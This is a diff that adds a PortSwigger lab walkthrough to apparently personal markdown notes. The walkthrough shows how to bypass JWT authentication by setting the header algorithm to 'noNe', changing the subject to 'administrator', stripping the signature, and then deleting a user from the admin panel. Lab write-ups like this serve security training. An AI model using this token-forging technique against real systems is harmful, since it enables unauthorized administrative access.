@@ -41,3 +41,47 @@
     6. Delete poor `carlos`.
 
 </details>
+
+<details>
+<summary>
+
+### Apprentice [lab](https://portswigger.net/web-security/jwt/lab-jwt-authentication-bypass-via-flawed-signature-verification):<br>JWT authentication bypass via flawed signature verification
+
+</summary>
+
+***This lab uses a JWT-based mechanism for handling sessions. The server is insecurely configured to accept unsigned JWTs.<br>To solve the lab, modify your session token to gain access to the admin panel at `/admin`, then delete the user `carlos`.<br>You can log in to your own account using the following credentials: `wiener:peter`***
+
+- Solution
+
+    1. Log in as `wiener:peter`.
+    2. Notice the cookie has been set to a generated JWT.
+    3. Go to [token.dev](https://token.dev/), to modify the JWT.
+        - from
+            ```json
+            {
+              "kid": "169ec1f2-8a4d-4b13-8681-93db8dfa58e2",
+              "alg": "RS256"
+            }
+            {
+              "iss": "portswigger",
+              "exp": 1720676204,
+              "sub": "wiener"
+            }
+            ```
+        - to
+            ```json
+            {
+              "kid": "169ec1f2-8a4d-4b13-8681-93db8dfa58e2",
+              "alg": "noNe"
+            }
+            {
+              "iss": "portswigger",
+              "exp": 1720676204,
+              "sub": "administrator"
+            }
+            ```
+    4. No signing key here, but the trailing `.` is required still.
+    5. Set the generated JWT as the cookie for the rest of the *requests*.
+    6. Delete poor `carlos`.
+
+</details>
